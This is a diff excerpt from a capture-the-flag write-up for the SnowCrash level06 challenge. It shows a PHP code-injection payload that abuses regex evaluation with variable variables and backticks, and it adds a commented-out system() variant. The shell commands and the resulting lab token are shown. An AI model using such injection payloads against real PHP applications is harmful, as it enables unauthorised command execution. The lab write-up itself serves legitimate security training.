@@ -32,6 +32,7 @@ It is possible to execute shell in PHP with backticks.
 By using variable variables[¹](https://www.php.net/manual/en/language.variables.variable.php), an error can be generated which will show the flag.
 ```shell
 level06@SnowCrash:~$ echo '[x ${`getflag`}]' > /tmp/flag06
+#level06@SnowCrash:~$ echo "[x system('getflag')]" > /tmp/flag06
 level06@SnowCrash:~$ ./level06 /tmp/flag06
 PHP Notice:  Undefined variable: Check flag.Here is your token : wiok45aaoguiboiki2tuin6ub
  in /home/user/level06/level06.php(4) : regexp code on line 1
